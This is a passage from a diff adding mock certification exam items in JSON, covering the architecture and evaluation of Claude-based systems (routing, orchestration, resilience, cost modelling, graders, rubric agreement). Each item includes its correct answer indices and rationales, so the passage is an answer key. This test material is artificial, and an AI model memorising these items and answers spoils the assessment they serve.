+        "Read/write separation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-16",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Routing workflow",
+        "Prompt modularity",
+        "Model tiering"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A large city's 311 digital assistant handles four distinct citizen request categories: pothole repairs, parking citations, water-main leaks, and zoning permits. Right now one 9,000-token system prompt covers every department's rules, causing frequent cross-department policy confusion and slow responses. Which architecture pattern simplifies accuracy and maintainability?",
+      "options": [
+        "Deploy a lightweight routing step with `claude-haiku-5-5` that classifies citizen intent and dispatches each request to a focused department-specific prompt",
+        "Append an additional 6,000 tokens of contradictory edge-case examples from every city department into the single monolithic system prompt",
+        "Spawn an unconstrained peer-to-peer multi-agent debate among four autonomous department bots for every citizen message, including simple hours lookups",
+        "Eliminate intent classification completely and ask citizens to memorize internal municipal department database codes before submitting inquiries"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "The routing workflow pattern separates lightweight intent classification from focused downstream handlers, keeping prompts narrow, cheaper, easier to own, and less prone to cross-policy interference.",
+      "missingCheck": "When one monolithic prompt accumulates conflicting instructions across unrelated request types, split it via an explicit classifier-router before adding more text.",
+      "optionRationales": [
+        "Correct: Routing via `claude-haiku-5-5` directs each inquiry to a lean, department-owned handler with narrow tools and clear instructions.",
+        "Incorrect: Expanding an already bloated prompt increases attention dilution, token cost, and maintenance friction whenever one department changes policy.",
+        "Incorrect: Multi-agent debate introduces heavy latency, token expense, and unpredictability for straightforward municipal intake requests.",
+        "Incorrect: Forcing citizens to look up internal database codes harms accessibility and undermines the purpose of a self-service 311 assistant."
+      ],
+      "keyPoints": [
+        "Routing pattern",
+        "Narrow handlers",
+        "Haiku classifier"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-17",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Orchestrator-workers",
+        "Dynamic decomposition",
+        "Bounded fan-out"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A pharmaceutical regulatory team generates draft Investigational New Drug (IND) briefing sections. Each compound requires a different set of analyses—some involve novel pediatric toxicology, others gene-delivery stability or multi-arm PK/PD tables—so subtasks cannot be fully hard-coded upfront. Which workflow pattern best balances flexibility with architectural control?",
+      "options": [
+        "A rigid three-step linear prompt chain that forces every single compound through the exact same toxicology and gene-therapy prompts sequentially",
+        "An unconstrained autonomous loop with unlimited recursion where any subagent can spawn additional subagents without depth or budget ceilings",
+        "A single giant zero-shot prompt stuffing every clinical dataset and FDA guidance manual into one call with no intermediate decomposition",
+        "An orchestrator-workers topology where a lead planner dynamically assigns tailored section subtasks to bounded specialist workers and synthesizes results"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Orchestrator-workers fits tasks whose subtask structure depends dynamically on the input—provided fan-out counts, worker scopes, and synthesis validation remain explicitly bounded.",
+      "missingCheck": "Distinguish fixed, repeatable pipelines (prompt chaining) from variable input-dependent decompositions (orchestrator-workers) before committing to an architecture.",
+      "optionRationales": [
+        "Incorrect: A rigid chain wastes tokens on irrelevant analyses (e.g., gene delivery for small molecules) and misses compound-specific regulatory modules.",
+        "Incorrect: Unbounded recursive agent spawning risks runaway costs, latency spikes, and un-auditable outputs in a regulated pharma environment.",
+        "Incorrect: Stuffing every dataset into one monolithic prompt degrades attention across heterogeneous regulatory sections and complicates SME review.",
+        "Correct: Orchestrator-workers dynamically plans only the required specialist sections with bounded parallelism, keeping costs predictable and review modular."
+      ],
+      "keyPoints": [
+        "Orchestrator-workers",
+        "Dynamic subtasks",
+        "Bounded fan-out"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-18",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Evaluator-optimizer",
+        "Loop termination",
+        "Cost control"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A wealth-management firm uses an evaluator-optimizer loop to refine retail client newsletters against FINRA communication standards before compliance review. Occasionally, the evaluator rejects subtle phrasing changes repeatedly, causing 14+ revision cycles and spiking API costs with zero measurable quality gain. What architectural guardrail resolves this failure mode?",
+      "options": [
+        "Remove the evaluator completely and send first-draft promotional copy directly to prospective brokerage clients with zero compliance checks",
+        "Enforce explicit loop termination: a strict max-iteration cap (e.g., 3 rounds), minimum score-delta stopping threshold, and human escalation on stall",
+        "Switch the evaluator to a slightly higher sampling temperature so it occasionally approves borderline copy randomly to prevent endless loops",
+        "Hide previous rejection feedback from the generator on each retry so every iteration starts fresh and avoids dwelling on earlier compliance edits"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Every evaluator-optimizer loop requires deterministic stopping criteria—iteration caps, convergence thresholds, and explicit escalation paths—to prevent oscillation and runaway token spend.",
+      "missingCheck": "Design exit conditions and fallback ownership for every iterative AI loop during architecture review, never assuming convergence automatically.",
+      "optionRationales": [
+        "Incorrect: Skipping compliance review violates FINRA rules and exposes the brokerage firm to regulatory sanctions and investor harm.",
+        "Correct: Capping iterations, halting on diminishing score improvements, and escalating unresolved drafts to human compliance stops oscillation predictably.",
+        "Incorrect: Randomizing approvals via higher temperature destroys consistency and lets non-compliant financial language slip through sporadically.",
+        "Incorrect: Hiding feedback turns structured refinement into blind guessing, reducing convergence probability even further."
+      ],
+      "keyPoints": [
+        "Loop termination",
+        "Max iterations",
+        "Human escalation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-19",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "ADR",
+        "Data residency",
+        "Tradeoff analysis"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A Nordic banking group's Architecture Review Board is deciding between single-region EU Claude hosting (lower cost, simpler compliance) versus dual-region active-active hosting across EU and US regions (lower global latency, higher failover capacity, stricter legal exposure). What makes an Architecture Decision Record (ADR) truly decision-grade for executive sign-off?",
+      "options": [
+        "A brief one-paragraph Slack recap naming the winning cloud region and citing informal vendor sales slide benchmarks without alternatives considered",
+        "A 90-page copied vendor marketing brochure highlighting general AI industry adoption statistics while omitting internal bank latency or cost projections",
+        "Structured documentation of decision context, compared alternatives, quantified latency/cost/legal tradeoffs, rejected options, and revisit triggers",
+        "A raw Terraform pull-request diff with no explanatory prose, delegating regulatory interpretation entirely to whichever engineer merges the branch"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "A decision-grade ADR captures context, explicit alternatives, quantified cost/SLA/compliance tradeoffs, rationale for rejected options, consequences, and objective revisit triggers.",
+      "missingCheck": "Confirm every high-stakes architecture decision records what was rejected and what changing condition (traffic, regulation, latency) forces re-evaluation.",
+      "optionRationales": [
+        "Incorrect: Informal Slack summaries omit traceable rationale, regulatory implications, and rejected alternatives required during banking audits.",
+        "Incorrect: Generic vendor marketing fails to ground the choice in the bank's specific latency SLAs, EU residency laws, and unit-cost models.",
+        "Correct: Quantified tradeoffs, rejected options, compliance drivers, and revisit triggers give both executives and future auditors durable clarity.",
+        "Incorrect: Infrastructure code shows what was deployed, not why alternatives were rejected or how legal risks were weighed."
+      ],
+      "keyPoints": [
+        "ADR governance",
+        "Quantified tradeoffs",
+        "Revisit triggers"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-20",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Stateless compute",
+        "Session persistence",
+        "Kubernetes"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An enterprise IT helpdesk runs a multi-turn Claude agent inside horizontally auto-scaled Kubernetes pods. During peak morning logins, users intermittently lose conversation history and pending ticket-approval prompts whenever a load balancer shifts follow-up HTTP requests to a different pod. Which architectural change fixes this?",
+      "options": [
+        "Replace Kubernetes horizontal autoscaling with a single oversized virtual machine running all global helpdesk conversations in one Python list",
+        "Disable load-balancer health checks and set container restart policies to never so running pods remain untouched regardless of memory pressure",
+        "Append full conversation histories inside unencrypted browser URL query parameters so every GET request replays prior tool outputs automatically",
+        "Externalize conversation state, tool outputs, and approval checkpoints into a durable shared store (e.g., Postgres/Redis) keyed by session ID"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Stateless API pods must persist multi-turn conversation histories, tool states, and approval checkpoints in an external durable store so horizontal scaling and restarts never lose sessions.",
+      "missingCheck": "Avoid storing active agent conversation state in local pod RAM; treat compute tiers as ephemeral and inspect multi-pod routing under load tests.",
+      "optionRationales": [
+        "Incorrect: A single VM creates a severe single point of failure, limits scale, and still loses all active sessions during OS patches or crashes.",
+        "Incorrect: Disabling health checks traps users on failing containers and worsens outages without solving multi-pod state loss.",
+        "Incorrect: URL query parameters hit length limits quickly, leak sensitive IT data into browser/proxy logs, and can be tampered with by clients.",
+        "Correct: External durable storage keeps every pod stateless, survives pod restarts cleanly, and supports reliable horizontal scaling across availability zones."
+      ],
+      "keyPoints": [
+        "Stateless compute",
+        "External session store",
+        "Horizontal scaling"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-21",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Resilience",
+        "Circuit breakers",
+        "Bulkheading"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "An omnichannel retail assistant orchestrates Claude alongside three internal APIs: product catalog, loyalty points, and legacy shipping tracking. When the shipping-tracking service slows from 150 ms to 25 seconds, worker thread pools saturate completely, taking down product Q&A and loyalty inquiries even though those paths do not need shipping data. Which resilience pattern prevents cascading failure?",
+      "options": [
+        "Isolate each downstream dependency with dedicated bulkheads, strict timeouts, and circuit breakers that fast-fail degraded shipping lookups gracefully",
+        "Double the global shared HTTP worker thread pool size and raise request timeouts to 60 seconds across every microservice uniformly",
+        "Merge shipping, loyalty, and catalog APIs inside one shared synchronous database transaction so every chat turn either succeeds everywhere or crashes",
+        "Route failed shipping calls into an unthrottled background retry queue that keeps querying the stalled shipping database ten times per second"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Bulkheads isolate thread/connection pools per dependency, while circuit breakers fail fast when a non-critical backend degrades so unrelated Claude workflows stay healthy.",
+      "missingCheck": "Check whether a slow secondary tool API shares connection pools or synchronous timeouts with core high-availability customer journeys.",
+      "optionRationales": [
+        "Correct: Per-dependency bulkheads, tight timeouts, and circuit breakers contain shipping stalls locally while allowing catalog and loyalty chat to keep serving.",
+        "Incorrect: Larger shared pools with longer timeouts simply delay saturation and increase memory exhaustion during prolonged downstream outages.",
+        "Incorrect: Coupling unrelated domains into one synchronous transaction widens blast radius and lowers overall composite availability.",
+        "Incorrect: Unthrottled retries hammer an already overloaded legacy service, turning minor degradation into a full cascading outage."
+      ],
+      "keyPoints": [
+        "Bulkhead isolation",
+        "Circuit breaker",
+        "Graceful degradation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-22",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Cost modeling",
+        "Token economics",
+        "Model tiering"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A SaaS support platform processes 1,000,000 ticket-triage requests per month. Each request averages 3,000 uncached input tokens and 500 output tokens. Using published 2026 rates—`claude-haiku-5-5` ($0.10 input / $0.50 output per MTok) versus `claude-sonnet-5-6` ($2.00 input / $10.00 output per MTok)—what is the monthly API cost difference between running 100% on Sonnet versus 100% on Haiku?",
+      "options": [
+        "Sonnet costs $5,500 per month versus $275 for Haiku, yielding a net monthly savings of $5,225 when routing triage requests to Haiku",
+        "Sonnet costs $11,000 per month versus $550 for Haiku, yielding a net monthly savings of $10,450 when routing triage requests to Haiku",
+        "Sonnet costs $22,000 per month versus $1,100 for Haiku, yielding a net monthly savings of $20,900 when routing triage requests to Haiku",
+        "Sonnet costs $7,000 per month versus $1,750 for Haiku, yielding a net monthly savings of $5,250 when routing triage requests to Haiku"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Accurate token-economics modeling separates total input and output millions of tokens explicitly: 3,000 MTok input + 500 MTok output = $6,000+$5,000 ($11,000) on Sonnet 5.6 vs $300+$250 ($550) on Haiku 5.5.",
+      "missingCheck": "Always verify total volume in millions of tokens (MTok) separately for input and output before comparing model tier pricing.",
+      "optionRationales": [
+        "Incorrect: $5,500 vs $275 halves the actual token volume (it corresponds to 500,000 requests rather than 1,000,000 monthly requests).",
+        "Correct: 1M × 3,000 = 3,000 MTok input and 1M × 500 = 500 MTok output. Sonnet: 3,000×$2 + 500×$10 = $11,000. Haiku: 3,000×$0.10 + 500×$0.50 = $550. Difference: $10,450/month.",
+        "Incorrect: $22,000 vs $1,100 doubles the actual token volume (2M monthly requests instead of 1M).",
+        "Incorrect: $7,000 vs $1,750 misapplies output rates and breaks the 20× price ratio between Sonnet 5.6 and Haiku 5.5."
+      ],
+      "keyPoints": [
+        "Token economics",
+        "Haiku vs Sonnet",
+        "MTok calculation"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-23",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Durable execution",
+        "Checkpointing",
+        "Idempotency"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A commercial real-estate underwriting agent runs a 12-minute workflow: (1) call a paid title-search API, (2) extract zoning rules from a 100-page appraisal PDF using Claude, (3) run flood-risk scoring, and (4) generate an executive credit memo. Today, a pod restart at minute 10 forces the entire workflow to rerun from step 1, double-billing paid APIs and LLM tokens. Which pattern fixes this?",
+      "options": [
+        "Increase pod memory limits by 4× and suppress SIGTERM shutdown signals during Kubernetes cluster upgrades so containers never terminate gracefully",
+        "Re-run all four steps sequentially inside one HTTP Lambda call with a 15-minute maximum execution window and no persistent logging storage",
+        "Implement durable workflow execution with deterministic step IDs, checkpointing completed step outputs so recovery resumes cleanly from step 4",
+        "Split the credit memo into smaller 50-word Claude prompts while re-invoking the paid title-search vendor API fresh on every retry attempt"
+      ],
+      "correctIndices": [
+        2
+      ],
+      "concept": "Durable execution frameworks checkpoint each completed step's deterministic output externally, enabling crash recovery to resume from the failed step without duplicate API charges or token replay.",
+      "missingCheck": "For long-running multi-step workflows touching paid external APIs or large PDF parses, verify step-level durability rather than assuming pods never restart.",
+      "optionRationales": [
+        "Incorrect: Larger memory and ignoring SIGTERM cannot prevent hardware failures, spot interruptions, or routine rolling deployments.",
+        "Incorrect: Monolithic long-running invocations fail all-or-nothing and still re-bill steps 1–3 on transient errors near completion.",
+        "Correct: Durable step checkpointing skips already completed paid API and LLM stages on restart, cutting recovery time and eliminating double billing.",
+        "Incorrect: Re-calling paid title-search APIs on every retry wastes vendor fees and increases underwriting latency unnecessarily."
+      ],
+      "keyPoints": [
+        "Durable execution",
+        "Step checkpointing",
+        "Replay safety"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-24",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Multi-tenancy",
+        "Noisy neighbor",
+        "Fair queueing"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A B2B legal SaaS shares one pooled Claude endpoint across 200 customers. Whenever two Fortune 500 tenants launch end-of-quarter batch document reviews consuming 92% of the account's tokens-per-minute quota, 198 smaller interactive customers experience severe HTTP 429 timeouts. Which multi-tenant architecture isolates interactive customers fairly?",
+      "options": [
+        "Raise client SDK timeout settings to three minutes uniformly across all tenants so smaller customers sit silently waiting behind giant batch jobs",
+        "Move the two Fortune 500 tenants onto the exact same first-in-first-out Redis list with no per-tenant quotas or priority differentiation rules",
+        "Disable API rate-limit errors inside the web UI by displaying a static cached error apology screen whenever overall account utilization exceeds 50%",
+        "Apply per-tenant token-bucket limits, separate interactive vs batch priority lanes, and reserve dedicated quota headroom for Tier-1 SLA traffic"
+      ],
+      "correctIndices": [
+        3
+      ],
+      "concept": "Preventing noisy-neighbor starvation in multi-tenant LLM platforms requires per-tenant rate budgets, traffic-class isolation (interactive vs async batch), and reserved priority headroom.",
+      "missingCheck": "Never mix latency-insensitive bulk tenant jobs and interactive user traffic in a single unpartitioned FIFO queue against one shared TPM quota.",
+      "optionRationales": [
+        "Incorrect: Longer waits worsen interactive user experience and mask starvation rather than allocating quota fairly across tenants.",
+        "Incorrect: A shared unprioritized FIFO queue guarantees giant bursts from two tenants head-of-line block everyone behind them.",
+        "Incorrect: Serving apology screens at 50% utilization wastes half of paid provider headroom unnecessarily without solving tenant contention.",
+        "Correct: Per-tenant token buckets, separated batch/interactive lanes (or Batch API), and reserved SLA pools prevent bulk jobs from starving interactive users."
+      ],
+      "keyPoints": [
+        "Noisy-neighbor isolation",
+        "Token-bucket limits",
+        "Priority lanes"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-25",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Async UX",
+        "HTTP 202",
+        "Long-horizon workflows"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A cloud-security portal runs deep 4-minute Claude architectural reviews over uploaded Terraform repositories containing 150 modules. Currently, a synchronous REST POST holds browser connections open until completion, triggering frequent API Gateway 29-second timeouts and user-facing 504 errors. What asynchronous request pattern fixes this cleanly?",
+      "options": [
+        "Return HTTP 202 Accepted immediately with a job ID, process analysis asynchronously on background workers, and stream progress via SSE/WebSocket or email webhook",
+        "Instruct users via banner text to disable browser caching, keep hitting Refresh every 15 seconds, and retry the entire POST upload whenever 504 appears",
+        "Configure the API Gateway to drop TLS encryption overhead during large Terraform reviews hoping the shortened handshake fits inside 29 seconds",
+        "Truncate every uploaded Terraform repository silently to the first 1,000 lines so the synchronous review always finishes comfortably under 20 seconds"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Long-horizon LLM analyses should decouple submission from execution using HTTP 202 job handles, durable background workers, and event-driven progress/completion notifications.",
+      "missingCheck": "Check gateway and load-balancer idle timeouts whenever an agentic workflow routinely runs longer than 20–30 seconds.",
+      "optionRationales": [
+        "Correct: HTTP 202 plus async workers and live SSE/WebSocket/webhook updates eliminate gateway timeouts and allow resumable status tracking across reloads.",
+        "Incorrect: Retrying failed POST uploads duplicates expensive 4-minute Claude jobs and compounds gateway load during peak hours.",
+        "Incorrect: Dropping TLS exposes sensitive infrastructure-as-code secrets and saves milliseconds, not minutes of inference duration.",
+        "Incorrect: Silently truncating Terraform repos hides security misconfigurations in omitted modules and gives false assurance to engineers."
+      ],
+      "keyPoints": [
+        "HTTP 202 Accepted",
+        "Async workers",
+        "Progress events"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-26",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Capacity planning",
+        "SLA modeling",
+        "Peak traffic"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "A national airline builds a Claude flight-disruption rebooking assistant. Normal traffic averages 20 requests/second, but major winter storms cause sudden 10× surges lasting 6 hours, coinciding with multi-turn retry spikes. Which two capacity-planning practices protect availability during storms? (Select two.)",
+      "options": [
+        "Model worst-case peak TPM including multi-turn tool-loop expansion and retries to pre-provision quota headroom or regional overflow profiles",
+        "Model peak tokens-per-minute using average normal-day weekday volume only, assuming storm-day spikes remain within standard burst tolerance",
+        "Remove circuit breakers and increase exponential retry attempts to 20 per passenger so requests persist aggressively during peak storm congestion",
+        "Configure the assistant to auto-route stranded passengers to a frontier deep-reasoning model for every simple gate-status check during storms",
+        "Pre-build deterministic degraded fallbacks—such as rule-based rebooking menus and queued callbacks—to activate automatically when LLM capacity saturates"
+      ],
+      "correctIndices": [
+        0,
+        4
+      ],
+      "concept": "Event-driven capacity planning models worst-case token amplification (retries + tool loops) rather than averages and pre-validates degraded non-LLM fallback tiers before spikes hit.",
+      "missingCheck": "Do not size enterprise TPM quotas from mean daily load—factor in multi-turn context growth, tool loops, and correlated storm/outage surges.",
+      "optionRationales": [
+        "Correct: Peak TPM modeling accounting for loops/retries ensures negotiated quota headroom and overflow profiles cover real storm demand.",
+        "Incorrect: Sizing solely from normal-day averages leaves the system catastrophically under-provisioned precisely when passengers rely on it most.",
+        "Incorrect: Aggressive 20-retry loops amplify throttling storms into self-inflicted denial of service for the rebooking platform.",
+        "Incorrect: Escalating trivial status checks to deep-reasoning models during spikes consumes scarce throughput quota and worsens passenger wait times.",
+        "Correct: Deterministic self-service fallbacks preserve passenger rebooking progress safely if LLM endpoints saturate or throttle during severe events."
+      ],
+      "keyPoints": [
+        "Worst-case TPM sizing",
+        "Storm-surge headroom",
+        "Degraded fallback tier"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-27",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Versioned workflows",
+        "Zero-downtime deployment",
+        "Checkpoints"
+      ],
+      "type": "multi",
+      "selectCount": 2,
+      "prompt": "An enterprise procurement platform deploys an updated agent workflow schema weekly. At any moment, roughly 400 multi-day contract-negotiation runs sit paused inside persistent checkpoints awaiting VP approval. A recent release renamed state fields, crashing all resumed legacy runs. Which two architecture practices ensure zero-downtime upgrades? (Select two.)",
+      "options": [
+        "Cancel and delete all 400 paused VP approval workflows automatically before deploying new container images each week to keep schemas uniform",
+        "Tag every persisted workflow instance with an immutable schema/graph version so resumed runs execute on their pinned compatible worker version",
+        "Maintain backward-compatible checkpoint deserializers or explicit versioned migration adapters before retiring legacy state-field formats",
+        "Store active negotiation state purely inside transient Kubernetes pod RAM so weekly rolling restarts naturally reset paused drafts to step one",
+        "Disable schema validation on deserialized checkpoints so missing or renamed approval fields silently default to empty strings on resume"
+      ],
+      "correctIndices": [
+        1,
+        2
+      ],
+      "concept": "Long-lived human-paused agent workflows require immutable workflow versioning or backward-compatible checkpoint migration adapters so code upgrades never corrupt in-flight runs.",
+      "missingCheck": "Always test resuming an old-version checkpoint against the new release candidate in staging before promoting stateful agent updates.",
+      "optionRationales": [
+        "Incorrect: Deleting 400 in-flight procurement negotiations discards executive approvals and disrupts active supplier contracts.",
+        "Correct: Version-pinned execution lets paused contracts finish cleanly on compatible logic while new contracts start on the latest workflow version.",
+        "Correct: Backward-compatible deserializers and explicit migration adapters prevent runtime crashes during staged transitions across schema revisions.",
+        "Incorrect: Transient pod RAM loses multi-day paused approvals on every deploy or node event, making the platform unusable.",
+        "Incorrect: Defaulting missing approval fields to empty strings risks silent approval bypass or corrupted contract terms."
+      ],
+      "keyPoints": [
+        "Version-pinned runs",
+        "Migration adapters",
+        "Zero-downtime upgrades"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-28",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "advanced",
+      "domain": "Solution Design and Architecture",
+      "topics": [
+        "Build vs buy",
+        "TCO modeling",
+        "Enterprise architecture"
+      ],
+      "type": "multi",
+      "selectCount": 3,
+      "prompt": "A global specialty insurer is deciding whether to build a custom claims-investigation agent using Amazon Bedrock and the Agent SDK versus purchasing a turnkey vertical SaaS copilot. Which three architectural evaluation criteria carry the highest strategic weight for a rigorous build-vs-buy decision? (Select three.)",
+      "options": [
+        "Data-sovereignty ownership, private VPC/KMS boundary control, and ability to enforce regulatory auditability across the full inference path",
+        "Degree of competitive IP differentiation, custom underwriting workflow flexibility, and direct control over evaluation suites and model routing",
+        "Whether the vendor's marketing website uses trendy minimalist illustrations and offers complimentary hackathon swag for engineering managers",
+        "Three-year total cost of ownership comparing SaaS seat/usage licenses against build engineering, maintenance, eval operations, and compliance overhead",
+        "Choosing whichever option maximizes total Kubernetes cluster count so the infrastructure team can showcase higher cloud hardware footprint internally",
+        "Selecting the turnkey SaaS automatically solely because its initial 10-user demo launched two weeks faster than the internal architecture blueprint"
+      ],
+      "correctIndices": [
+        0,
+        1,
+        3
+      ],
+      "concept": "Rigorous enterprise build-vs-buy decisions balance data sovereignty/compliance ownership, strategic IP and eval control, and realistic multi-year TCO including ongoing engineering maintenance.",
+      "missingCheck": "Do not compare SaaS list pricing only against API token bills—include FTE engineering, evaluation maintenance, incident on-call, and compliance audit costs.",
+      "optionRationales": [
+        "Correct: Regulated insurers must verify KMS, VPC boundary control, retention guarantees, and full audit lineage before choosing vendor SaaS vs owned stack.",
+        "Correct: Core underwriting differentiation favors custom workflows, proprietary evals, and flexible model tiering over rigid vendor templates.",
+        "Incorrect: Marketing aesthetics and swag have zero bearing on enterprise risk, differentiation, or long-term financial viability.",
+        "Correct: A realistic 3-year TCO weighs SaaS licenses fairly against total build, upkeep, evaluation, and security engineering costs.",
+        "Incorrect: Optimizing for cluster count creates wasteful operational overhead unrelated to business outcomes.",
+        "Incorrect: Demo speed measures prototype polish, not long-term regulatory fit, extensibility, integration depth, or multi-year unit economics."
+      ],
+      "keyPoints": [
+        "Data sovereignty",
+        "IP & eval control",
+        "3-year TCO"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-29",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "beginner",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Deterministic graders",
+        "LLM-as-a-judge",
+        "Eval design"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "A freight forwarder evaluates a Claude shipment-extraction pipeline that produces structured JSON containing ISO-3166 country codes, HS tariff numbers, container weights, and a brief natural-language anomaly note. Currently, the team pays `claude-opus-5-6` as an LLM judge to check every single field, including valid JSON syntax and country-code formats. What evaluation redesign improves accuracy and cuts cost?",
+      "options": [
+        "Use deterministic code-based assertions for JSON schema, ISO codes, numeric bounds, and lookups; reserve LLM-as-a-judge strictly for the free-text note",
+        "Replace `claude-opus-5-6` with an even larger frontier model as the sole judge for JSON brackets, regex patterns, and integer range verification",
+        "Eliminate automated verification completely and rely solely on random monthly spot-checks by customer-service representatives on live shipments",
+        "Ask the extractor model inside the same generation turn to append a self-graded score from 1 to 10 and trust every record scoring 8 or higher"
+      ],
+      "correctIndices": [
+        0
+      ],
+      "concept": "Code-based graders provide 100% deterministic, zero-cost verification for schemas, enums, regexes, and business invariants; reserve LLM-as-a-judge for nuanced open-ended text rubrics.",
+      "missingCheck": "Never spend LLM-judge tokens checking properties that a fast unit test, JSON Schema validator, or lookup table verifies with exact precision.",
+      "optionRationales": [
+        "Correct: Splitting deterministic code checks from rubric-based LLM evaluation makes CI faster, cheaper, and completely reliable on strict formats.",
+        "Incorrect: Larger LLM judges still introduce non-determinism and unnecessary spend for trivially computable syntactic checks.",
+        "Incorrect: Dropping automated evals lets silent format regressions slip straight into production customs filings.",
+        "Incorrect: Self-graded scores within the same output turn suffer severe overconfidence bias and fail to catch systematic schema mistakes."
+      ],
+      "keyPoints": [
+        "Deterministic graders",
+        "Hybrid eval stack",
+        "Cost-effective judging"
+      ]
+    },
+    {
+      "id": "CCAR-P-S07-30",
+      "cert": "CCAR-P",
+      "week": 4,
+      "day": 3,
+      "slot": "full_mock",
+      "setNumber": 7,
+      "difficulty": "intermediate",
+      "domain": "Evaluation, Testing, and Optimization",
+      "topics": [
+        "Inter-annotator agreement",
+        "Cohen's kappa",
+        "SME rubrics"
+      ],
+      "type": "single",
+      "selectCount": 1,
+      "prompt": "Before calibrating an automated LLM judge for clinical-trial summary quality, a biotech team asks two senior physicians to independently score 200 outputs as Pass or Fail. They achieve only 58% raw agreement (Cohen's kappa = 0.16), largely disputing what qualifies as a 'minor omission.' What should the team do next?",
+      "options": [
+        "Average the two physicians' conflicting scores silently and immediately deploy the automated judge as a mandatory CI/CD production release gate",
+        "Run joint adjudication sessions to tighten the rubric with explicit pass/fail anchors and boundary examples, re-labeling until kappa reaches reliable agreement",
+        "Discard both physician reviews completely and generate synthetic Pass/Fail ground-truth labels using zero-shot prompting with no domain guidance",
+        "Keep the vague rubric unchanged and ask the exact same physicians to label 2,000 more outputs hoping volume alone eliminates disagreement"
+      ],
+      "correctIndices": [
+        1
+      ],
+      "concept": "Low inter-annotator agreement (Cohen's kappa) signals ambiguous rubric definitions; automated LLM judges cannot exceed the reliability of human ground-truth labels.",
+      "missingCheck": "Measure human SME agreement before calibrating any LLM judge—poor rubric clarity simply automates inconsistent grading at scale.",
+      "optionRationales": [
+        "Incorrect: Averaging noisy, contradictory labels bakes undefined quality standards directly into a flaky CI release gate.",
+        "Correct: Adjudicating disagreements into concrete rubric anchors and edge-case examples establishes consistent ground truth before training/prompting the judge.",
